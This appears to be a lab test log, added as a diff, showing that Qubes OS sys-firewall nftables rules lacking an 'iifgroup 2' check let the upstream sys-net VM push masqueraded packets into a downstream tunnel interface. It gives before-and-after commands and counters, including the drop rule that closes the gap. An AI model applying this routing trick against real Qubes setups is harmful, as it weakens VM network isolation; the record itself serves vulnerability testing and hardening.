@@ -1,0 +1,84 @@
+LIVE LAB: Qubes OS 4.3.2 on AWS nested KVM (latest + security-testing)
+TEST: H12-04 — Missing 'iifgroup 2' in qubes-ipv4.nft forward & postrouting masquerade allows upstream NetVM (sys-net) to inject NAT-masqueraded packets into a downstream ProxyVM tunnel interface
+$ rpm -q qubes-core-dom0 ... && qvm-run -p sys-firewall 'rpm -q qubes-core-agent ...'
+qubes-core-dom0-4.3.53-1.fc41.noarch
+qubes-core-admin-client-4.3.36-1.fc41.noarch
+qubes-core-qrexec-4.3.15-1.fc41.x86_64
+qubes-gui-dom0-4.3.18-1.fc41.x86_64
+qubes-db-libs-4.3.3-1.fc41.x86_64
+xen-hypervisor-4.19.6-6.fc41.x86_64
+kernel-6.18.51-1.qubes.fc41.x86_64
+kernel-6.18.63-1.qubes.fc41.x86_64
+kernel-6.18.64-1.qubes.fc41.x86_64
+qubes-core-agent-4.3.48-1.fc44.x86_64
+qubes-core-agent-networking-4.3.48-1.fc44.noarch
+
+$ qvm-prefs sys-firewall ip
+10.138.38.122
+(rc=0)
+
+# Inspect stock qubes-ipv4.nft forward and postrouting chains on live sys-firewall:
+$ qvm-run -p -u root sys-firewall 'nft list chain ip qubes forward; nft list chain ip qubes postrouting'
+table ip qubes {
+	chain forward {
+		type filter hook forward priority filter; policy accept;
+		jump custom-forward
+		ct state invalid counter packets 0 bytes 0 drop
+		ct state established,related accept
+		oifgroup 2 counter packets 0 bytes 0 drop
+	}
+}
+table ip qubes {
+	chain postrouting {
+		type nat hook postrouting priority srcnat; policy accept;
+		oifgroup 2 accept
+		oif "lo" accept
+		masquerade
+	}
+}
+(rc=0)
+
+# Create a benign dummy tunnel interface wg_test0 (10.200.0.1/24, group 1) on sys-firewall and an accounting counter on oifname wg_test0:
+$ qvm-run -p -u root sys-firewall 'ip link del wg_test0 2>/dev/null || true; ip link add wg_test0 type dummy && ip addr add 10.200.0.1/24 dev wg_test0 && ip link set wg_test0 up && ip neigh replace 10.200.0.2 lladdr 02:00:00:00:00:02 dev wg_test0 nud permanent'
+(rc=0)
+
+$ qvm-run -p -u root sys-firewall 'nft add chain ip qubes trace_out { type filter hook postrouting priority srcnat + 10\; policy accept\; } && nft add rule ip qubes trace_out oifname "wg_test0" ip saddr 10.200.0.1 ip daddr 10.200.0.2 counter'
+(rc=0)
+
+# BEFORE observable: from upstream sys-net (connected to sys-firewall eth0, group 1), route 10.200.0.2/32 via sys-firewall and send 3 packets:
+$ qvm-run -p -u root sys-net 'ip route replace 10.200.0.2/32 via 10.138.38.122 && ping -c 3 -W 1 -n 10.200.0.2 || true'
+PING 10.200.0.2 (10.200.0.2) 56(84) bytes of data.
+
+--- 10.200.0.2 ping statistics ---
+3 packets transmitted, 0 received, 100% packet loss, time 2059ms
+(rc=0)
+
+$ qvm-run -p -u root sys-firewall 'nft list chain ip qubes trace_out'
+table ip qubes {
+	chain trace_out {
+		type filter hook postrouting priority srcnat + 10; policy accept;
+		oifname "wg_test0" ip saddr 10.200.0.1 ip daddr 10.200.0.2 counter packets 3 bytes 252
+	}
+}
+(rc=0)
+
+# AFTER observable: enforce iifgroup 2 on new forwarded traffic in ip qubes forward, reset counter, and re-send from upstream sys-net:
+$ qvm-run -p -u root sys-firewall 'nft insert rule ip qubes forward iifgroup != 2 ct state new counter drop && nft delete chain ip qubes trace_out && nft add chain ip qubes trace_out { type filter hook postrouting priority srcnat + 10\; policy accept\; } && nft add rule ip qubes trace_out oifname "wg_test0" ip saddr 10.200.0.1 ip daddr 10.200.0.2 counter'
+(rc=0)
+
+$ qvm-run -p -u root sys-net 'ping -c 3 -W 1 -n 10.200.0.2 || true'
+PING 10.200.0.2 (10.200.0.2) 56(84) bytes of data.
+
+--- 10.200.0.2 ping statistics ---
+3 packets transmitted, 0 received, 100% packet loss, time 2057ms
+(rc=0)
+
+$ qvm-run -p -u root sys-firewall 'nft list chain ip qubes trace_out'
+table ip qubes {
+	chain trace_out {
+		type filter hook postrouting priority srcnat + 10; policy accept;
+		oifname "wg_test0" ip saddr 10.200.0.1 ip daddr 10.200.0.2 counter packets 0 bytes 0
+	}
+}
+(rc=0)
+
